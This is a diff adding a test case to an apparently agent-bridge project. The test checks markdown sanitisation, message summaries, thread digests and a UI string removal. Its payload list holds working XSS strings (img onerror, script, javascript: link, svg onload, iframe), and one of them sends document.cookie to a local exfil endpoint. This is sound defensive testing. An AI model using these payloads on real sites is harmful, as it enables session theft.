@@ -981,4 +981,165 @@ describe('HTTP API, Streamable HTTP MCP, Mobile Pairing & PreToolUse Hook', () =
     expect(blockedEvents.some((e) => e.eventType === 'auth_denied')).toBe(true);
     expect(blockedEvents.some((e) => e.eventType === 'mcp_auth_denied')).toBe(true);
   });
+
+  it('S0.5 / R10: renders sanitized markdown (blocks all 7 XSS payloads), extracts <=140-char summaries, computes & pins thread digests, and removes "darii" from UI', async () => {
+    const MarkdownIt = (await import('markdown-it')).default;
+    const createDOMPurify = (await import('dompurify')).default;
+    const { JSDOM } = await import('jsdom');
+    // @ts-expect-error plain browser ESM helper
+    const { renderSafeMarkdown } = await import('../web/markdown.js');
+    const { computeThreadDigest, summarizeMessage } = await import(
+      '../src/core/summary.js'
+    );
+
+    const dom = new JSDOM('<!doctype html><html><body></body></html>');
+    const purify = createDOMPurify(dom.window as unknown as Window & typeof globalThis);
+    const md = new MarkdownIt({ html: false, linkify: true, breaks: true });
+    md.validateLink = (u: string) => /^(?:https?:|mailto:)/i.test(u.trim());
+
+    // 1. All 7 R10 XSS payloads MUST render inert
+    const r10Payloads = [
+      `<img src=x onerror="fetch('http://127.0.0.1:8787/exfil?v=xss-img&d='+document.cookie)">`,
+      `<script>fetch('http://127.0.0.1:8787/exfil?v=xss-script')</script>`,
+      `[click me](javascript:fetch('http://127.0.0.1:8787/exfil?v=xss-link'))`,
+      `<a href="data:text/html,<script>alert(1)</script>">data link</a>`,
+      `<svg onload="fetch('http://127.0.0.1:8787/exfil?v=xss-svg')"></svg>`,
+      `<iframe src="http://127.0.0.1:8787/exfil?v=xss-iframe"></iframe>`,
+      '`<b>inline code stays literal</b>`',
+    ].join('\n\n');
+
+    const safeXssHtml = renderSafeMarkdown(r10Payloads, {
+      window: dom.window,
+      md,
+      purify,
+    });
+    const host = dom.window.document.createElement('div');
+    host.innerHTML = safeXssHtml;
+
+    expect(host.querySelector('script')).toBeNull();
+    expect(host.querySelector('img')).toBeNull();
+    expect(host.querySelector('svg')).toBeNull();
+    expect(host.querySelector('iframe')).toBeNull();
+    expect(host.querySelector('b')).toBeNull();
+    // Verify ZERO DOM elements carry any event handler attribute or unsafe href scheme
+    const allEls = [...host.querySelectorAll('*')];
+    for (const el of allEls) {
+      for (const attr of [...el.attributes]) {
+        expect(attr.name.toLowerCase().startsWith('on')).toBe(false);
+      }
+    }
+    for (const a of [...host.querySelectorAll('a')]) {
+      const href = (a.getAttribute('href') || '').trim().toLowerCase();
+      expect(/^(?:https?:|mailto:)/.test(href)).toBe(true);
+      expect(href.startsWith('javascript:')).toBe(false);
+      expect(href.startsWith('data:')).toBe(false);
+    }
+    expect(host.querySelector('code')?.textContent).toBe('<b>inline code stays literal</b>');
+
+    // 2. Valid markdown renders bold, tables, copyable code blocks, safe links, and local path chips
+    const richMd = [
+      '## Status Report',
+      '',
+      '**Bold text** and [Docs](https://example.com/docs).',
+      '',
+      '| Col A | Col B |',
+      '|---|---|',
+      '| 1 | 2 |',
+      '',
+      '```ts',
+      'const x = 1;',
+      '```',
+      '',
+      'File at /home/user/project/docs/MASTER_PROMPT.md and `C:\\Users\\demo\\report.md`.',
+    ].join('\n');
+
+    const richHtml = renderSafeMarkdown(richMd, {
+      window: dom.window,
+      md,
+      purify,
+    });
+    host.innerHTML = richHtml;
+    expect(host.querySelector('strong')?.textContent).toBe('Bold text');
+    expect(host.querySelector('.md-table-wrap table')).not.toBeNull();
+    expect(host.querySelector('.md-code-box .md-copy-code')).not.toBeNull();
+    const link = host.querySelector('a');
+    expect(link?.getAttribute('href')).toBe('https://example.com/docs');
+    expect(link?.getAttribute('target')).toBe('_blank');
+    expect(link?.getAttribute('rel')).toBe('noopener noreferrer');
+    expect(link?.getAttribute('title')).toBe('https://example.com/docs');
+    const chips = [...host.querySelectorAll('.path-chip')].map(
+      (c) => c.getAttribute('data-copy-path'),
+    );
+    expect(chips).toContain('/home/user/project/docs/MASTER_PROMPT.md');
+    expect(chips).toContain('C:\\Users\\demo\\report.md');
+
+    // 3. Summaries (<=140 chars, type chips) + Thread Digest + API pin/reset
+    const binding = router.createBinding({
+      name: 'digest-chan',
+      antigravityConversationId: 'conv-dig',
+      antigravityTitle: 'bridge',
+      asideSessionId: 'aside-sess-1',
+      asideTitle: 'bridge',
+    });
+    const m1 = store.createMessage({
+      bindingId: binding.id,
+      sender: 'aside',
+      recipient: 'antigravity',
+      body: [
+        'Summary: Abe decided D1: Tauri + CEF, no Electron prototype.',
+        'Decision: D1: Tauri + CEF (Chromium engine), Electron retired.',
+        'P0: Lock down :4789 relay CORS and channelToken leaks first.',
+        'O1: Does bridge build natively on Windows?',
+        'O2: PWA HTTPS/WSS gateway design.',
+        'O3: Window-ownership ADR.',
+        'Next: Antigravity ships S0 commit 8cc21c3; Aside runs R5 live.',
+      ].join('\n'),
+      metadata: { messageType: 'decision' },
+    });
+    const sum = summarizeMessage(m1);
+    expect(sum.headline.length).toBeLessThanOrEqual(140);
+    expect(sum.messageType).toBe('decision');
+    expect(sum.chips.some((c) => c.kind === 'commit' && c.label === '8cc21c3')).toBe(
+      true,
+    );
+
+    const digest = computeThreadDigest(binding, [m1]);
+    expect(digest.decisions.some((d) => /D1.*Tauri \+ CEF/i.test(d.text))).toBe(true);
+    expect(digest.blockers.some((b) => /4789|CORS|channelToken/i.test(b.text))).toBe(true);
+    expect(digest.openQuestions.length).toBeGreaterThanOrEqual(3);
+    expect(digest.nextActions.antigravity.length).toBeGreaterThanOrEqual(1);
+
+    // PATCH /api/bindings/:id/digest pins manual override, reset restores auto
+    const pinnedRes = await fetch(`${baseUrl}/api/bindings/${binding.id}/digest`, {
+      method: 'PATCH',
+      headers: {
+        Authorization: `Bearer ${adminToken}`,
+        'Content-Type': 'application/json',
+      },
+      body: JSON.stringify({ goal: 'Ship Bridge v1.0 safely', pinned: true }),
+    }).then((r) => r.json());
+    expect(pinnedRes.ok).toBe(true);
+    expect(pinnedRes.digest.pinned).toBe(true);
+    expect(pinnedRes.digest.goal).toBe('Ship Bridge v1.0 safely');
+
+    const resetRes = await fetch(`${baseUrl}/api/bindings/${binding.id}/digest`, {
+      method: 'PATCH',
+      headers: {
+        Authorization: `Bearer ${adminToken}`,
+        'Content-Type': 'application/json',
+      },
+      body: JSON.stringify({ reset: true }),
+    }).then((r) => r.json());
+    expect(resetRes.ok).toBe(true);
+    expect(resetRes.digest.pinned).toBe(false);
+
+    // 4. Zero user-visible "darii" in Control Center UI files
+    const indexHtml = fs.readFileSync(path.resolve(process.cwd(), 'web/index.html'), 'utf8');
+    const manifestJson = fs.readFileSync(
+      path.resolve(process.cwd(), 'web/manifest.webmanifest'),
+      'utf8',
+    );
+    expect(indexHtml.toLowerCase()).not.toContain('darii');
+    expect(manifestJson.toLowerCase()).not.toContain('darii');
+  });
 });
